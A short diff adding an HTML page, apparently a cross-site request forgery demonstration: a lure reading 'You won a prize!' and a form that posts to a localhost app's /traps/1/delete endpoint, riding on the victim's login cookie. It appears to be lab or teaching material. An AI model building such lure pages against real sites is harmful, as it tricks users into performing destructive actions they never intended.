@@ -1,0 +1,7 @@
+<!doctype html>
+<!-- The attacker's page. Served from port 8000, it targets the app on port 5000. -->
+<h1>You won a prize!</h1>
+<!-- Hidden form that deletes trap number 1 using the victim's own login cookie -->
+<form method="post" action="https://localhost:5000/traps/1/delete">
+  <button>Claim prize</button>
+</form>
